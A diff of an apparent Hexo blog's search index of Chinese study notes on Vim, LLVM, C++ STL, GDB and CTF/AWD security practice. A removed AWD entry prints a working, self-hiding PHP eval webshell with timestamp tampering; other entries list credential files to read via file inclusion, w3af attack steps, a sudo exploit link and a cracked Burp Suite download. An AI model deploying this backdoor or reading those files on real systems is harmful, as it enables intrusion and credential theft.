+~&#x2F;.vim&#x2F;ftdetect&#x2F;中的文件同样也会在vim启动时就运行。有些时候可能没有这个目录。ftdetect代表的是“filetype detection（文件类型检测）”。此目录中的文件应该用自动命令（autocommands）来检测和设置文件的类型，除此之外并无其他。也就是说，它们只该有一两行而已。
+&#x2F;.vim&#x2F;ftplugin&#x2F;此目录中的文件有些不同。当vim给缓冲区的filetype设置一个值时，vim将会在&#x2F;.vim&#x2F;ftplugin&#x2F; 目录下来查找和filetype相同名字的文件。例如你运行set filetype&#x3D;derp这条命令后，vim将查找&#x2F;.vim&#x2F;ftplugin&#x2F;derp.vim此文件，如果存在就运行它。不仅如此，它还会运行ftplugin下相同名字的子目录中的所有文件，如&#x2F;.vim&#x2F;ftplugin&#x2F;derp&#x2F;这个文件夹下的文件都会被运行。每次启用时，应该为不同的文件类型设置局部缓冲选项，如果设置为全局缓冲选项的话，将会覆盖所有打开的缓冲区。
+~&#x2F;.vim&#x2F;indent&#x2F;这里面的文件和ftplugin中的很像，它们也是根据它们的名字来加载的。它放置了相关文件类型的缩进。例如python应该怎么缩进，java应该怎么缩进等等。其实放在ftplugin中也可以，但单独列出来只是为了方便文件管理和理解。
+~&#x2F;.vim&#x2F;compiler&#x2F;和indent很像，它放的是相应文件类型应该如何编译的选项。
+&#x2F;.vim&#x2F;after&#x2F;这里面的文件也会在vim每次启动的时候加载，不过是等待&#x2F;.vim&#x2F;plugin&#x2F;加载完成之后才加载after里的内容，所以叫做after。
+~&#x2F;.vim&#x2F;spell&#x2F;拼写检查脚本。
+]]></content>
+      <categories>
+        <category>Computer</category>
+      </categories>
+  </entry>
+  <entry>
+    <title>LLVM</title>
+    <url>/2025/02/04/25013/</url>
+    <content><![CDATA[
+前端（Front-End）：处理高级语言（如 C&#x2F;C++&#x2F;Obj-C）的编译，生成中间表示（IR）
+优化器（Optimizer）：对中间表示进行优化，提高代码执行效率
+后端（Back-End）：将优化后的中间表示转换为目标平台的机器码
+
+当用户编写的 C&#x2F;C++&#x2F;Obj-C 代码输入到 Clang 前端时，Clang 会执行以下步骤：
+
+词法分析（Lexical Analysis）：将源代码转换为标记（tokens）
+语法分析（Syntax Analysis）：将标记转换为抽象语法树（AST）
+语义分析（Semantic Analysis）：检查语义正确性，生成中间表示（IR）
+
+生成的抽象语法树（AST）通过进一步处理，转换为 LLVM 的中间表示（IR）这个中间表示是一种平台无关的低级编程语言，用于连接前端和后端
+在前端，Clang 将高级语言代码转换为为 LLVM 的中间表示（IR）
+LLVM 的优化器
+Analysis pass
+Transform pass
+作用：
+
+常量折叠（Constant Folding）：将编译时已知的常量表达式直接计算并替换。
+循环优化（Loop Optimizations）：如循环展开、循环交换等，以提高循环执行效率。
+死代码消除（Dead Code Elimination）：移除不必要的代码，提高执行效率。 经过优化后的 IR 是一个更高效的中间表示，准备好进行后续的代码生成。
+
+LLVM 后端
+
+指令选择（Instruction Selection）：将 IR 转换为目标架构的汇编指令
+寄存器分配（Register Allocation）：为指令分配合适的寄存器
+指令调度（Instruction Scheduling）：优化指令执行顺序，以提高指令流水线的效率
+代码布局（Code Layout）：调整代码的排列顺序，以适应目标硬件的执行特性
+代码生成（Code Generation）：生成目标平台的汇编代码和最终的机器码。 最终，LLVM 后端输出目标平台的可执行文件
+
+]]></content>
+      <categories>
+        <category>Compiler</category>
       </categories>
   </entry>
   <entry>
@@ -1632,161 +1664,6 @@ cron
       </categories>
   </entry>
   <entry>
-    <title>第一次AWD</title>
-    <url>/2021/09/06/12599/</url>
-    <content><![CDATA[1.迅速使用winscp下载全部站，常见的路径为&#x2F;var&#x2F;www&#x2F;、&#x2F;app
-使用d盾扫描，看一下哪个手快的大佬先行getshell
-或者查看最近修改的文件
-白嫖大佬在各个靶机里的木马，连接上找flag
-2查看当前cms的版本，搜索相关漏洞
-3不死马：
-&lt;?php ignore_user_abort(true);set_time_limit(0);unlink(__FILE__); $file = &#x27;fla2.php&#x27;;$code = &#x27;&lt;?php if(md5($_GET[&quot;pass&quot;])==&quot;1a1dc91c907325c69271ddf0c944bc72&quot;)&#123;@eval($_POST[a]);&#125; ?&gt;&#x27;; while (1)&#123; &lt;br&gt; file_put_contents($file,$code); system(&#x27;touch -m -d &quot;2018-12-01 09:10:12&quot; .fla2.php&#x27;); usleep(5000); &#125; ?&gt;
-
-ignore_user_abort(true);函数设置与客户机断开是否会终止脚本的执行。这里设置为true则忽略与用户的断开，即使与客户机断开脚本仍会执行。
-set_time_limit()函数设置脚本最大执行时间。这里设置为0，即没有时间方面的限制。
-unlink(__FILE__)删除文件本身，以起到隐蔽自身的作用。
-while循环内每隔usleep(5000)即写新的后门文件
-system()执行的命令用于修改文件的创建或修改时间，可以绕过“find –name ‘*.php’ –mmin -10”命令检测最近10分钟修改或新创建的PHP文件，但不一定有用，可选。
-
-蚁剑?pass&#x3D;pass连接，密码a，执行时删除本体存在于内存中
-相关文章可查看不死马_a674212706的博客-CSDN博客
-4 kill -9 pid可杀除一般进程
-5 木马文件配合404页面容易被忽略
-]]></content>
-      <categories>
-        <category>Hacker</category>
-      </categories>
-  </entry>
-  <entry>
-    <title>C++_STL</title>
-    <url>/2025/01/17/25010/</url>
-    <content><![CDATA[vector动态数组vector vc 
-vc.back()  返回最后一个元素
-vc.front(） 第一个元素
-swap()	交换两个Vector。
-push_back()	在Vector最后添加一个元素。
-pop_back()	它从向量中删除最后一个元素。
-empty()	判断Vector是否为空（返回true时为空）
-insert()	它将在指定位置插入新元素va.insert(va.begin()+1,1,4); 
-erase()	删除指定的元素
-resize()	它修改向量的大小。
-clear()	它从向量中删除所有元素。
-size()	返回Vector元素数量的大小。
-capacity()	返回vector所能容纳的元素数量(在不重新分配内存的情况下）
-assign()	它将新值分配给向量。
-operator&#x3D;()	它将新值分配给向量容器。
-operator	它访问指定的元素。
-end()	返回最末元素的迭代器(实指向最末元素的下一个位置)
-emplace()	它将在位置pos之前插入一个新元素。
-emplace_back()	它在末尾插入一个新元素。
-rend()	它指向向量的第一个元素之前的元素。
-rbegin()	它指向向量的最后一个元素。
-begin()	返回第一个元素的迭代器。
-max_size()	返回Vector所能容纳元素的最大数量（上限）。
-cend()	它指向量中的last-last-element。
-cbegin()	它指向量的第一个元素。
-crbegin()	它指的是向量的最后一个字符。
-crend()	它指的是向量的第一个元素之前的元素。
-data()	它将向量的数据写入数组。
-shrink_to_fit()	它减少了容量并使它等于向量的大小。
-stack 栈s.push(ele)	元素ele入栈，增加元素 
-s.pop()	移除栈顶元素
-s.top()	取得栈顶元素（但不删除）
-s.empty()	检测栈内是否为空，空为真 
-s.size()	返回栈内元素的个数
-queue 队列q.front()	返回队首元素
-q.back()	返回队尾元素 
-q.push(element)	尾部添加一个元素element 进队
-q.pop()	删除第一个元素 出队 
-q.size()	返回队列中元素个数，返回值类型unsigned int 
-q.empty()	判断是否为空，队列为空，返回true 
-deque双端队列#include
-deque dq;
-push_back(x)&#x2F;push_front(x)	把x插入队尾后&#x2F;队首
-back()&#x2F;front()	返回队尾 &#x2F; 队首元素
-pop_back() &#x2F; pop_front()	删除队尾 &#x2F; 队首元素 
-erase(iterator it)	删除双端队列中的某一个元素
-erase(iterator first,iterator last) 删除双端队列(first,last)的元素
-empty()	判断deque是否空
-size()	返回deque的元素数量 
-clear()	清空deque
-sort(q.begin(), q.end())  从小到大
-map影射std::map&lt;int,int&gt;::iterator it&#x3D;a.begin(); 迭代器
-myMap.insert(std::pair&lt;int, std::string&gt;(1, “one”));myMap.insert(std::make_pair(2, “two”));myMap[3] &#x3D; “three”; &#x2F;&#x2F; 使用索引操作符插入
-std::cout &lt;&lt; myMap[1] &lt;&lt; std::endl; &#x2F;&#x2F; 输出 “one”
-遍历 
-for (const auto &amp;pair : myMap) {    std::cout &lt;&lt; pair.first &lt;&lt; “: “ &lt;&lt; pair.second &lt;&lt; std::endl; }
-查找
-auto it &#x3D; myMap.find(2); if (it !&#x3D; myMap.end()) {    std::cout &lt;&lt; “Found: “ &lt;&lt; it-&gt;second &lt;&lt; std::endl; } else {    std::cout &lt;&lt; “Not found” &lt;&lt; std::endl; }
-删除
-myMap.erase(1); &#x2F;&#x2F; 删除键为1的元素
-算法accumulate	元素统计binary_search	二分查找copy	拷贝copy_backward	逆向拷贝copy_n	拷贝n个元素count	计数count_if	在特定条件下计数equal	判断两个区间相等与否ﬁll	填充元素ﬁll_n	填充元素n次ﬁnd	循环查找ﬁnd_if	循环查找符合特定条件元素ﬁnd_end	查找某个子序列的最后一次出现点ﬁnd_ﬁrst_of	查找某个元素首次出现点for_each	对区间内的每隔一元素实行某种操作is_heap	判断某区间是否为一个heapis_sorted	判断某区间是否已排序lexicographical_compare	以字典顺序进行比较max	获取最大值max_element	最大值所在位置merge	合并两个序列min	获取最小值min_element	最小值所在位置next_permutation	获取下一个排列组合pre_permutation	获取前一个排列组合partial_sort	局部排序partial_sum	局部求和partition	分割remove	删除某类元素remove_copy	删除某类元素并将结果拷贝到另一个容器中remove_if	有条件的删除某类元素replace	替换某类元素replace_if	有条件的替换reverse	反转序列sort	排序(不稳定)stable_partition	分割并保持元素的相对次序stable_sort	分割并保持相等元素的相对位置(稳定排序算法)unique	取出重复性元素make_heap	创建堆push_heap	堆插入pop_heap	堆删除sort_heap	堆排序
-迭代器&#x2F;&#x2F; vector中：typedef T* iterator;iterator begin();iterator end();find(v.beign(), v.end(), 5);
-&#x2F;&#x2F; list中typedef list_iterator&lt;T, T&amp;, T*&gt; iterator;iterator begin();iterator end();find(l.begin(), l.end(), 5);
-适配器template &lt; class T, class Container &#x3D; deque &gt;class stack { … };
-template &lt; class T, class Container &#x3D; deque &gt;class queue { … };
-]]></content>
-      <categories>
-        <category>Computer</category>
-      </categories>
-  </entry>
-  <entry>
-    <title>Vim-Backup</title>
-    <url>/2025/01/26/25011/</url>
-    <content><![CDATA[VIM 
-q1 记录宏1 q停止记录
-ctrl+a 对数字进行加一操作。这里它会增加第二行中的数字
-ctrl+v 进入可视化块模式，允许用户选择一个文本块24l4jd$p
-​	24l4j 选择向右移动24次数，向下4行   kjhl
-​	d：删除（cut）高亮选中的块
-​	$：将光标移动到当前行的行尾。
-​	p：在光标位置之后粘贴之前删除的文本块
-vim .vimrc
-setlocal noswapfile “ 不要生成swap文件
-set bufhidden&#x3D;hide “ 当buffer被丢弃的时候隐藏它
-colorscheme evening “ 设定配色方案
-set number “ 显示行号
-set cursorline “ 突出显示当前行
-set ruler “ 打开状态栏标尺
-set shiftwidth&#x3D;2 “ 设定 &lt;&lt; 和 &gt;&gt; 命令移动时的宽度为 2
-set softtabstop&#x3D;2 “ 使得按退格键时可以一次删掉 2 个空格
-set tabstop&#x3D;2 “ 设定 tab 长度为 2
-set nobackup “ 覆盖文件时不备份
-set autochdir “ 自动切换当前目录为当前文件所在的目录
-set backupcopy&#x3D;yes “ 设置备份时的行为为覆盖
-set hlsearch “ 搜索时高亮显示被找到的文本
-set noerrorbells “ 关闭错误信息响铃
-set novisualbell “ 关闭使用可视响铃代替呼叫
-set t_vb&#x3D; “ 置空错误铃声的终端代码
-set matchtime&#x3D;2 “ 短暂跳转到匹配括号的时间
-set magic “ 设置魔术
-set smartindent “ 开启新行时使用智能自动缩进
-set backspace&#x3D;indent,eol,start “ 不设定在插入状态无法用退格键和 Delete 键删除回车符
-set cmdheight&#x3D;1 “ 设定命令行的行数为 1
-set laststatus&#x3D;2 “ 显示状态栏 (默认值为 1, 无法显示状态栏)
-set statusline&#x3D;\ %&lt;%F[%1*%M%*%n%R%H]%&#x3D;\ %y\ %0(%{&amp;fileformat}\ %{&amp;encoding}\ Ln\ %l,\ Col\ %c&#x2F;%L%) “ 设置在状态行显示的信息
-set foldenable “ 开始折叠
-set foldmethod&#x3D;syntax “ 设置语法折叠
-set foldcolumn&#x3D;0 “ 设置折叠区域的宽度
-setlocal foldlevel&#x3D;1 “ 设置折叠层数为 1
-nnoremap  @&#x3D;((foldclosed(line(‘.’)) &lt; 0) ? ‘zc’ : ‘zo’) “ 用空格键来开关折叠
-~&#x2F;.vim&#x2F;autoload&#x2F;它是一个非常重要的目录，尽管听起来比实际复杂。简而言之，它里面放置的是当你真正需要的时候才被自动加载运行的文件，而不是在vim启动时就加载。
-~&#x2F;.vim&#x2F;colors&#x2F;是用来存放vim配色方案的。
-~&#x2F;.vim&#x2F;plugin&#x2F;存放的是每次启动vim都会被运行一次的插件，也就是说只要你想在vim启动时就运行的插件就放在这个目录下。我们可以放从vim-plug官方下载下来的插件.vim
-~&#x2F;.vim&#x2F;syntax&#x2F;语法描述脚本。我们放有关文本（比如c语言）语法相关的插件
-~&#x2F;.vim&#x2F;doc&#x2F;为插件放置文档的地方。例如:help的时候可以用到。
-~&#x2F;.vim&#x2F;ftdetect&#x2F;中的文件同样也会在vim启动时就运行。有些时候可能没有这个目录。ftdetect代表的是“filetype detection（文件类型检测）”。此目录中的文件应该用自动命令（autocommands）来检测和设置文件的类型，除此之外并无其他。也就是说，它们只该有一两行而已。
-&#x2F;.vim&#x2F;ftplugin&#x2F;此目录中的文件有些不同。当vim给缓冲区的filetype设置一个值时，vim将会在&#x2F;.vim&#x2F;ftplugin&#x2F; 目录下来查找和filetype相同名字的文件。例如你运行set filetype&#x3D;derp这条命令后，vim将查找&#x2F;.vim&#x2F;ftplugin&#x2F;derp.vim此文件，如果存在就运行它。不仅如此，它还会运行ftplugin下相同名字的子目录中的所有文件，如&#x2F;.vim&#x2F;ftplugin&#x2F;derp&#x2F;这个文件夹下的文件都会被运行。每次启用时，应该为不同的文件类型设置局部缓冲选项，如果设置为全局缓冲选项的话，将会覆盖所有打开的缓冲区。
-~&#x2F;.vim&#x2F;indent&#x2F;这里面的文件和ftplugin中的很像，它们也是根据它们的名字来加载的。它放置了相关文件类型的缩进。例如python应该怎么缩进，java应该怎么缩进等等。其实放在ftplugin中也可以，但单独列出来只是为了方便文件管理和理解。
-~&#x2F;.vim&#x2F;compiler&#x2F;和indent很像，它放的是相应文件类型应该如何编译的选项。
-&#x2F;.vim&#x2F;after&#x2F;这里面的文件也会在vim每次启动的时候加载，不过是等待&#x2F;.vim&#x2F;plugin&#x2F;加载完成之后才加载after里的内容，所以叫做after。
-~&#x2F;.vim&#x2F;spell&#x2F;拼写检查脚本。
-]]></content>
-      <categories>
-        <category>Computer</category>
-      </categories>
-  </entry>
-  <entry>
     <title>GDB</title>
     <url>/2025/02/01/25012/</url>
     <content><![CDATA[find . -name “*.[ch]” | xargs grep “#include” | sort | uniq 
@@ -1821,44 +1698,6 @@ c(continue) —— 从一个断点处，直接运行至下一个断点处【VS�
 ]]></content>
       <categories>
         <category>Computer</category>
-      </categories>
-  </entry>
-  <entry>
-    <title>LLVM</title>
-    <url>/2025/02/04/25013/</url>
-    <content><![CDATA[
-前端（Front-End）：处理高级语言（如 C&#x2F;C++&#x2F;Obj-C）的编译，生成中间表示（IR）
-优化器（Optimizer）：对中间表示进行优化，提高代码执行效率
-后端（Back-End）：将优化后的中间表示转换为目标平台的机器码
-
-当用户编写的 C&#x2F;C++&#x2F;Obj-C 代码输入到 Clang 前端时，Clang 会执行以下步骤：
-
-词法分析（Lexical Analysis）：将源代码转换为标记（tokens）
-语法分析（Syntax Analysis）：将标记转换为抽象语法树（AST）
-语义分析（Semantic Analysis）：检查语义正确性，生成中间表示（IR）
-
-生成的抽象语法树（AST）通过进一步处理，转换为 LLVM 的中间表示（IR）这个中间表示是一种平台无关的低级编程语言，用于连接前端和后端
-在前端，Clang 将高级语言代码转换为为 LLVM 的中间表示（IR）
-LLVM 的优化器
-Analysis pass
-Transform pass
-作用：
-
-常量折叠（Constant Folding）：将编译时已知的常量表达式直接计算并替换。
-循环优化（Loop Optimizations）：如循环展开、循环交换等，以提高循环执行效率。
-死代码消除（Dead Code Elimination）：移除不必要的代码，提高执行效率。 经过优化后的 IR 是一个更高效的中间表示，准备好进行后续的代码生成。
-
-LLVM 后端
-
-指令选择（Instruction Selection）：将 IR 转换为目标架构的汇编指令
-寄存器分配（Register Allocation）：为指令分配合适的寄存器
-指令调度（Instruction Scheduling）：优化指令执行顺序，以提高指令流水线的效率
-代码布局（Code Layout）：调整代码的排列顺序，以适应目标硬件的执行特性
-代码生成（Code Generation）：生成目标平台的汇编代码和最终的机器码。 最终，LLVM 后端输出目标平台的可执行文件
-
-]]></content>
-      <categories>
-        <category>Compiler</category>
       </categories>
   </entry>
   <entry>
@@ -2027,6 +1866,41 @@ IPv6 不是下一代互联网的全部，而是下一代互联网创新的起点
       </categories>
   </entry>
   <entry>
+    <title>HTTP头</title>
+    <url>/2021/02/15/23694/</url>
+    <content><![CDATA[ If-Modified-Since：记录页面的最后修改时间。当客户端访问页面时，服务器会将页面最后修改时间通过 Last-Modified 标识由服务器发往客户端，客户端记录修改时间，再次请求本地存在的cache页面时，客户端会通过 If-Modified-Since 头将先前服务器端发过来的最后修改时间戳发送回去，服务器端通过这个时间戳判断客户端的页面是否是最新的，如果不是最新的，则返回新的内容，如果是最新的，则 返回 304 告诉客户端其本地 cache 的页面是最新的，于是客户端就可以直接从本地加载页面了，这样在网络上传输的数据就会大大减少，同时也减轻了服务器的负担。
+[Cache-Control max-age&#x3D;0]：Cache-Control no-cache — 强制每次请求直接发送给源服务器，而不经过本地缓存版本的校验。这对于需要确认认证应用很有用（可以和public结合使用），或者严格要求使用最新数据 的应用（不惜牺牲使用缓存的所有好处）
+Pragma 当”no-cache”出现在请求消息中时，应用程序应当向原始服务器推送此请求，即使它已经在上次请求时已经缓存了一份拷贝。这样将保证客户端能接收到最权威的回应。它也用来在客户端发现其缓存中拷贝不可用或过期时，对拷贝进行强制刷新。cache-controlmax-age&gt;0 时 直接从游览器缓存中 提取max-age&lt;&#x3D;0 时 向server 发送http 请求确认 ,该资源是否有修改有的话 返回200 ,无的话 返回304.
+]]></content>
+      <categories>
+        <category>Hacker</category>
+      </categories>
+  </entry>
+  <entry>
+    <title>W3AF简单应用</title>
+    <url>/2021/08/15/38971/</url>
+    <content><![CDATA[WGF是一个we应用安全的攻击、审计平台，通过增加插件来对功能进行扩展。这是一款用python写的工具，可以查看所有源代码。支持GUL，也支持命令行模式。
+本框架拥有三种类型的插件：漏洞挖掘挖掘(discowe ry)、漏洞分析（aunit）和漏洞攻击(attack)。漏洞挖掘插件只负责一件事情：搜寻新的URL、表单和其它注入点(injection points)。Web spider便是一个经典的漏洞挖掘插件。这个插件以一个URL为输入，然后得到一个或多个注入点。当用户使用多个这种类型的插件时，这些插件会运行这样的循环：如果插件A在第一次运行时发现了一个新的URlL,w3af内核将这个urL传递给插件B。如果插件b发现了一个新的URL，它也将被发送给插件A。这个过程将一直持续下去，所有的插件都将运行工作，占用应用资源，直到无法运行漏洞挖掘应用。
+漏洞分析插件则获取那些漏洞挖掘插件找到的注入点，为了发现漏洞，混洞分析插件会向所有可注入点发送特别设计的数据。例如使用一个漏洞分析插件来获取SQL注入的漏洞。漏涓攻击插件的作用是利用分析插件发现的漏洞。它们通常会得到一个远程服务器的shell，或者一个利用SQL注入漏洞获取的远程数据库表。
+kali终端中输入w3af_console 启动控制台
+help显示可用命令参数，所有菜单均提供help view set back命令
+用view命令列出所有可配置参数，set用于改变一个值，back返回上一层菜单
+输入plugins启动插件
+输入“crawl find_backdoors phpinfo web_spider”，启用 find_backdoors 、phpinfo 和web_spider三个插件
+输入list audit 列出所有用于漏洞的插件
+输入命令”audit blind_sqli file_upload os_commanding sql xss”启用这五个插件
+输入”list output” 设置输出插件。
+输入”output config text_file”设置输出信息的存储文件
+输入”view”查看存储设置参数
+输入”set output_file &#x2F;home&#x2F;w3af.txt”设置输出文件，back返回上一级
+输入”target”、”set target [http://192.168.1.3:8080/2/index.php“ &#x2F;&#x2F;设置目标地址参数
+“star”开始攻击
+]]></content>
+      <categories>
+        <category>Hacker</category>
+      </categories>
+  </entry>
+  <entry>
     <title>文件包含漏洞</title>
     <url>/2021/07/05/39427/</url>
     <content><![CDATA[include_once()如果该文件中的代码已经被包含了，则不会再次包含
@@ -2060,30 +1934,6 @@ allow_url_include &#x3D; On
 Windows系统：
 c:\boot.ini &#x2F;&#x2F; 查看系统版本c:\windows\system32\inetsrv\MetaBase.xml &#x2F;&#x2F; IIS配置文件c:\windows\repair\sam &#x2F;&#x2F; 存储Windows系统初次安装的密码c:\ProgramFiles\mysql\my.ini &#x2F;&#x2F; MySQL配置c:\ProgramFiles\mysql\data\mysql\user.MYD &#x2F;&#x2F; MySQL root密码c:\windows\php.ini &#x2F;&#x2F; php 配置信息Linux&#x2F;Unix系统：
 &#x2F;etc&#x2F;passwd &#x2F;&#x2F; 账户信息&#x2F;etc&#x2F;shadow &#x2F;&#x2F; 账户密码文件&#x2F;usr&#x2F;local&#x2F;app&#x2F;apache2&#x2F;conf&#x2F;httpd.conf &#x2F;&#x2F; Apache2默认配置文件&#x2F;usr&#x2F;local&#x2F;app&#x2F;apache2&#x2F;conf&#x2F;extra&#x2F;httpd-vhost.conf &#x2F;&#x2F; 虚拟网站配置&#x2F;usr&#x2F;local&#x2F;app&#x2F;php5&#x2F;lib&#x2F;php.ini &#x2F;&#x2F; PHP相关配置&#x2F;etc&#x2F;httpd&#x2F;conf&#x2F;httpd.conf &#x2F;&#x2F; Apache配置文件&#x2F;etc&#x2F;my.conf &#x2F;&#x2F; mysql 配置文件
-]]></content>
-      <categories>
-        <category>Hacker</category>
-      </categories>
-  </entry>
-  <entry>
-    <title>W3AF简单应用</title>
-    <url>/2021/08/15/38971/</url>
-    <content><![CDATA[WGF是一个we应用安全的攻击、审计平台，通过增加插件来对功能进行扩展。这是一款用python写的工具，可以查看所有源代码。支持GUL，也支持命令行模式。
-本框架拥有三种类型的插件：漏洞挖掘挖掘(discowe ry)、漏洞分析（aunit）和漏洞攻击(attack)。漏洞挖掘插件只负责一件事情：搜寻新的URL、表单和其它注入点(injection points)。Web spider便是一个经典的漏洞挖掘插件。这个插件以一个URL为输入，然后得到一个或多个注入点。当用户使用多个这种类型的插件时，这些插件会运行这样的循环：如果插件A在第一次运行时发现了一个新的URlL,w3af内核将这个urL传递给插件B。如果插件b发现了一个新的URL，它也将被发送给插件A。这个过程将一直持续下去，所有的插件都将运行工作，占用应用资源，直到无法运行漏洞挖掘应用。
-漏洞分析插件则获取那些漏洞挖掘插件找到的注入点，为了发现漏洞，混洞分析插件会向所有可注入点发送特别设计的数据。例如使用一个漏洞分析插件来获取SQL注入的漏洞。漏涓攻击插件的作用是利用分析插件发现的漏洞。它们通常会得到一个远程服务器的shell，或者一个利用SQL注入漏洞获取的远程数据库表。
-kali终端中输入w3af_console 启动控制台
-help显示可用命令参数，所有菜单均提供help view set back命令
-用view命令列出所有可配置参数，set用于改变一个值，back返回上一层菜单
-输入plugins启动插件
-输入“crawl find_backdoors phpinfo web_spider”，启用 find_backdoors 、phpinfo 和web_spider三个插件
-输入list audit 列出所有用于漏洞的插件
-输入命令”audit blind_sqli file_upload os_commanding sql xss”启用这五个插件
-输入”list output” 设置输出插件。
-输入”output config text_file”设置输出信息的存储文件
-输入”view”查看存储设置参数
-输入”set output_file &#x2F;home&#x2F;w3af.txt”设置输出文件，back返回上一级
-输入”target”、”set target [http://192.168.1.3:8080/2/index.php“ &#x2F;&#x2F;设置目标地址参数
-“star”开始攻击
 ]]></content>
       <categories>
         <category>Hacker</category>
@@ -2248,15 +2098,6 @@ r4: IF  (H1  AND E4)   THEN    H2   (0.2)
 ]]></content>
       <categories>
         <category>Computer</category>
-      </categories>
-  </entry>
-  <entry>
-    <title>zip伪加密</title>
-    <url>/2021/02/05/45361/</url>
-    <content><![CDATA[zip伪加密是在文件头的加密标志位做修改，进而再打开文件时识被别为加密压缩包一个 ZIP 文件由三个部分组成：压缩源文件数据区+压缩源文件目录区+压缩源文件目录结束标志压缩源文件数据区：50 4B 03 04：这是头文件标记（0x04034b50）  *14 00：解压文件所需 pkware 版本00 00：全局方式位标记（有无加密）（有加密就是09 00改为00 00 即可打开伪加密zip）08 00：压缩方式5A 7E：最后修改文件时间F7 46：最后修改文件日期16 B5 80 14：CRC-32校验（1480B516）19 00 00 00：压缩后尺寸（25）17 00 00 00：未压缩尺寸（23）07 00：文件名长度00 00：扩展记录长度6B65792E7478740BCECC750E71ABCE48CDC9C95728CECC2DC849AD284DAD0500压缩源文件目录区：*50 4B 01 02：目录中文件文件头标记(0x02014b50)3F 00：压缩使用的 pkware 版本14 00：解压文件所需 pkware 版本00 00：全局方式位标记（有无加密，这个更改这里进行伪加密，改为09 00打开就会提示有密码了）08 00：压缩方式5A 7E：最后修改文件时间F7 46：最后修改文件日期16 B5 80 14：CRC-32校验（1480B516）19 00 00 00：压缩后尺寸（25）17 00 00 00：未压缩尺寸（23）07 00：文件名长度24 00：扩展字段长度00 00：文件注释长度00 00：磁盘开始号00 00：内部文件属性20 00 00 00：外部文件属性00 00 00 00：局部头部偏移量6B65792E7478740A00200000000000010018006558F04A1CC5D001BDEBDD3B1CC5D001BDEBDD3B1CC5D001压缩源文件目录结束标志：50 4B 05 06：目录结束标记00 00：当前磁盘编号00 00：目录区开始磁盘编号01 00：本磁盘上纪录总数01 00：目录区中纪录总数59 00 00 00：目录区尺寸大小3E 00 00 00：目录区对第一张磁盘的偏移量00 00：ZIP 文件注释长度
-]]></content>
-      <categories>
-        <category>Hacker</category>
       </categories>
   </entry>
   <entry>
@@ -2515,6 +2356,43 @@ sqlmap:
       </categories>
   </entry>
   <entry>
+    <title>CVE-2021-3156 sudo提权漏洞</title>
+    <url>/2021/09/06/52578/</url>
+    <content><![CDATA[开源poc：https://github.com/blasty/CVE-2021-3156.git
+影响版本：
+
+
+
+1  2
+Sudo 1.8.2 – 1.8.31p2  Sudo 1.9.0 – 1.9.5p1
+
+
+
+不受影响版本：
+
+
+
+1
+sudo &#x3D;&gt;1.9.5p2
+
+
+
+可用 sudo –version查看版本
+
+判断方式：sudoedit -s &#x2F; sudoedit开头报错表示存在CVE-2021-3156漏洞
+下载解压
+
+查看可用版本
+
+根据自己靶机系统运行
+
+获得sudo权限
+]]></content>
+      <categories>
+        <category>Hacker</category>
+      </categories>
+  </entry>
+  <entry>
     <title>JAVA+BurpSuitePro</title>
     <url>/2021/01/06/55602/</url>
     <content><![CDATA[先从吾爱破解论坛下载工具：https://down.52pojie.cn/Tools/Network_Analyzer/Burp_Suite_Pro_v1.7.37_Loader_Keygen.zip 工具运行需要Java环境，请自行安装，此处不赘述。解压完后双击keygen |
@@ -2635,19 +2513,6 @@ MapReduce对词频统计的过程
       </categories>
   </entry>
   <entry>
-    <title>BurpSuite+Clash</title>
-    <url>/2021/09/05/61577/</url>
-    <content><![CDATA[Burpsuite上层代理功能：
-Project Opitons选项下的Connections子选项，勾选Upstream Proxy Server这个板块
-“Add”添加代理，这里Destination host是要指定使用代理ip的主机，输入*代表对所有主机使用代理
-Proxy host是代理ip，这里我是以clash举例子，所以我写clash的本地IP，如果是其他的HTTP代理ip，就直接填写到这里，
-Proxy port就是端口，clash的本地端口是7890,所以我这里写7890，其他HTTP代理ip的端口是啥，就写啥，最后一个选项，选择无就好，点击OK
-]]></content>
-      <categories>
-        <category>Hacker</category>
-      </categories>
-  </entry>
-  <entry>
     <title>CTF常用在线工具</title>
     <url>/2021/01/30/64965/</url>
     <content><![CDATA[http://ctf.ssleye.com/
@@ -2698,37 +2563,22 @@ Baudot Code, Baudot-Murray Code (online tool) | Boxentriq
       </categories>
   </entry>
   <entry>
-    <title>CVE-2021-3156 sudo提权漏洞</title>
-    <url>/2021/09/06/52578/</url>
-    <content><![CDATA[开源poc：https://github.com/blasty/CVE-2021-3156.git
-影响版本：
-
-
-
-1  2
-Sudo 1.8.2 – 1.8.31p2  Sudo 1.9.0 – 1.9.5p1
-
-
-
-不受影响版本：
-
-
-
-1
-sudo &#x3D;&gt;1.9.5p2
-
-
-
-可用 sudo –version查看版本
-
-判断方式：sudoedit -s &#x2F; sudoedit开头报错表示存在CVE-2021-3156漏洞
-下载解压
-
-查看可用版本
-
-根据自己靶机系统运行
-
-获得sudo权限
+    <title>BurpSuite+Clash</title>
+    <url>/2021/09/05/61577/</url>
+    <content><![CDATA[Burpsuite上层代理功能：
+Project Opitons选项下的Connections子选项，勾选Upstream Proxy Server这个板块
+“Add”添加代理，这里Destination host是要指定使用代理ip的主机，输入*代表对所有主机使用代理
+Proxy host是代理ip，这里我是以clash举例子，所以我写clash的本地IP，如果是其他的HTTP代理ip，就直接填写到这里，
+Proxy port就是端口，clash的本地端口是7890,所以我这里写7890，其他HTTP代理ip的端口是啥，就写啥，最后一个选项，选择无就好，点击OK
+]]></content>
+      <categories>
+        <category>Hacker</category>
+      </categories>
+  </entry>
+  <entry>
+    <title>zip伪加密</title>
+    <url>/2021/02/05/45361/</url>
